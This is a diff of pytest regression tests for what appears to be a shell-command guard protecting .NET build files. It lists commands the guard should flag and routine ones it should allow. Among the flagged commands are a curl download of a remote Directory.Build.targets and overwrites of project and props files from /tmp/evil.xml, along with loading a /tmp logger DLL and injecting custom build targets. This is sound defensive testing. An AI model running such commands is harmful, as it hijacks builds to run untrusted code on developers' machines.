@@ -691,3 +691,27 @@ def test_r5_task_assembly_and_empty_env():
                                                        "</RestoreTaskAssemblyFile></PropertyGroup></Project>")))
     assert _r(_write("/r/P/Properties/launchSettings.json", '{"profiles":{"a":{"commandName":"Project",'
                      '"environmentVariables":{"DOTNET_STARTUP_HOOKS":""}}}}')) is None
+
+
+# ---- QA round 6 regressions --------------------------------------------------------
+@pytest.mark.parametrize("cmd", [
+    "cat > App.csproj <<'EOF'\n<Project/>\nEOF\ncp /tmp/x Directory.Build.props\nEOF",
+    "cat > App.csproj <<'EOF'\n<Project/>\nEOF\ncurl -sLo Directory.Build.targets http://e\nEOF",
+    "xmllint --output Directory.Build.props /tmp/evil.xml", "xmllint --output App.csproj /tmp/evil.xml",
+    "yq -Pi '.x=1' global.json", "yq --inplace=true '.x=1' global.json",
+    "sed -n -f /tmp/x.sed Directory.Build.props", "awk -f /tmp/w.awk Directory.Build.props",
+    "sed -n '1,99w App.csproj' /tmp/evil.xml", "sed 's/^//gw App.csproj' /tmp/e", "sed -n 'w App.csproj' /tmp/e",
+    "dotnet build --logger:/tmp/e.dll", "dotnet build --property:CustomAfterMicrosoftCommonTargets=/tmp/x",
+    "dotnet restore --configfile /tmp/n.config", "dotnet test -p:VSTestTestAdapterPath=/tmp/a",
+])
+def test_r6_asks(cmd):
+    assert _ours(_r(_shell(cmd))), cmd
+
+
+@pytest.mark.parametrize("cmd", [
+    "dotnet test -l:\"trx;LogFileName=TestResults/r.trx\"", "dotnet test @test.rsp", "dotnet test -a ./adapters",
+    "dotnet test --test-adapter-path .", "yq '.sdk' global.json", "dotnet build -bl:/tmp/b.binlog",
+    "dotnet test --logger \"trx;LogFileName=a.trx\" --results-directory /tmp/r",
+])
+def test_r6_routine(cmd):
+    assert _r(_shell(cmd)) is None, cmd
